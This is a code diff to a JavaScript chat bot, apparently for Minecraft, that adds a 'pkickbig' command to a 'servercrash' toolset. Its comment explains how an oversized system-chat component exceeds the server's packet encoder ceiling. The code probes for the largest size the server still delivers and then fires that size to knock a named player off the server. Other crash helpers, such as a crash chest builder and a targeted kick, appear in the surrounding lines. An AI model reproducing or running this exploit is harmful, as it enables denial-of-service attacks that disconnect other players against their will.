@@ -5,6 +5,8 @@ const {
     parseChestArgs,
     clampDoublings,
     buildCrashChest,
+    chatKick,
+    CHAT_SHOTS,
     targetedKick,
     SEED_LENGTH,
     BYTES_PER_CHAR
@@ -139,6 +141,31 @@ const METHODS = {
             if (!ctx.run(command)) return ctx.reply('Core is not ready; the kick was not sent.');
 
             return ctx.reply(`Kick aimed at ${name}, that connection only.`);
+        }
+    },
+    // The oversized system-chat vector: one component built from a storage
+    // string, resolved server-side into a packet past the encoder ceiling. The
+    // server skips anything over that ceiling instead of closing the connection,
+    // so the size that actually kicks is the biggest one it still delivers. The
+    // bot starts high, steps down until a probe reaches its own client, then
+    // fires that size at the target. One connection, nobody else.
+    pkickbig: {
+        description: 'targeted kick by oversized system chat, sized to what this server delivers',
+        run: async ctx => {
+            const name = String(ctx.args[1] || '').trim();
+            if (!name) return ctx.reply(`Usage: ${ctx.prefix}servercrash pkickbig <player> [startRefs]`);
+
+            const asked = parseInt(ctx.args[2], 10);
+            const startRefs = Number.isFinite(asked) && asked > 0 ? asked : undefined;
+
+            const result = await chatKick(ctx, name, startRefs ? { startRefs } : {});
+            if (!result.ok) return ctx.reply(result.error);
+
+            return ctx.reply(
+                `Kick aimed at ${name}: ${result.refs} refs, ` +
+                `~${(result.chars / 1048576).toFixed(1)} MB component, ` +
+                `${CHAT_SHOTS} shots, that connection only.`
+            );
         }
     },
     // The chest is built exactly as `crashchest` builds it, then broken with
